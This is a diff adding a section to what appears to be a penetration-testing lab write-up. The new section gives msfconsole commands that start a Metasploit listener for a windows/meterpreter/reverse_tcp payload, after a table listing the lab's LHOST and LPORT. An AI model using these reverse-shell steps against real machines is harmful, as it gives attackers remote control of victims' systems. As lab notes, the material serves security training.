@@ -155,3 +155,14 @@ Unfortunately, WinPEAS will not run without freezing, so this part of the lab ca
 | Payload | LHOST | LPORT |
 | -------- | -------- | -------- |
 | windows/meterpreter/reverse_tcp | 10.0.17.24 | 8000 |
+
+
+### Metasploit Listener
+
+To set up a listener with msfconsole, use the following commands:  
+`msfconsole -q`  
+`use payload windows/meterpreter/reverse_tcp`  
+`show options`  
+`set LHOST <KALI IP>`  
+`set LPORT 8000`  
+`exploit -j`
